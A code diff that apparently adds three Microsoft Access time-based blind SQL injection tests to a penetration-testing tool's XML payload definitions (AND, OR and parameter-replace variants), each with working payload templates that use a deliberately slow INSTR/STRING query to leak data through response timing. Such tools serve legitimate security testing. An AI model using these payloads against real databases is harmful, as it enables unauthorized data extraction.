@@ -1687,6 +1687,45 @@
         </details>
     </test>
 
+    <test>
+        <title>Microsoft Access AND time-based blind (heavy query)</title>
+        <stype>5</stype>
+        <level>3</level>
+        <risk>2</risk>
+        <clause>1,2,3,9</clause>
+        <where>1</where>
+        <!-- Note: searching for a long string of same characters inside of another one is quadratic (i.e. there is no need for a readable table), while both branches of IIF() are being evaluated if its condition has a subquery -->
+        <vector>AND [RANDNUM]=INSTR(STRING(IIF([INFERENCE],[SLEEPTIME]00000,1),'a'),STRING(10000,'a')&amp;'b')</vector>
+        <request>
+            <payload>AND [RANDNUM]=INSTR(STRING([SLEEPTIME]00000,'a'),STRING(10000,'a')&amp;'b')</payload>
+        </request>
+        <response>
+            <time>[DELAYED]</time>
+        </response>
+        <details>
+            <dbms>Microsoft Access</dbms>
+        </details>
+    </test>
+
+    <test>
+        <title>Microsoft Access OR time-based blind (heavy query)</title>
+        <stype>5</stype>
+        <level>3</level>
+        <risk>3</risk>
+        <clause>1,2,3,9</clause>
+        <where>1</where>
+        <vector>OR [RANDNUM]=INSTR(STRING(IIF([INFERENCE],[SLEEPTIME]00000,1),'a'),STRING(10000,'a')&amp;'b')</vector>
+        <request>
+            <payload>OR [RANDNUM]=INSTR(STRING([SLEEPTIME]00000,'a'),STRING(10000,'a')&amp;'b')</payload>
+        </request>
+        <response>
+            <time>[DELAYED]</time>
+        </response>
+        <details>
+            <dbms>Microsoft Access</dbms>
+        </details>
+    </test>
+
     <!-- End of time-based blind tests -->
 
     <!-- Time-based blind tests - Numerous clauses -->
@@ -2164,6 +2203,25 @@
             <dbms>Informix</dbms>
         </details>
     </test>
+    <test>
+        <title>Microsoft Access time-based blind - Parameter replace (heavy query)</title>
+        <stype>5</stype>
+        <level>5</level>
+        <risk>2</risk>
+        <clause>1,2,3,9</clause>
+        <where>3</where>
+        <vector>INSTR(STRING(IIF([INFERENCE],[SLEEPTIME]00000,1),'a'),STRING(10000,'a')&amp;'b')</vector>
+        <request>
+            <payload>INSTR(STRING([SLEEPTIME]00000,'a'),STRING(10000,'a')&amp;'b')</payload>
+        </request>
+        <response>
+            <time>[DELAYED]</time>
+        </response>
+        <details>
+            <dbms>Microsoft Access</dbms>
+        </details>
+    </test>
+
     <!-- End of time-based blind tests - Parameter replace -->
 
     <!-- Time-based blind tests - ORDER BY, GROUP BY clause -->
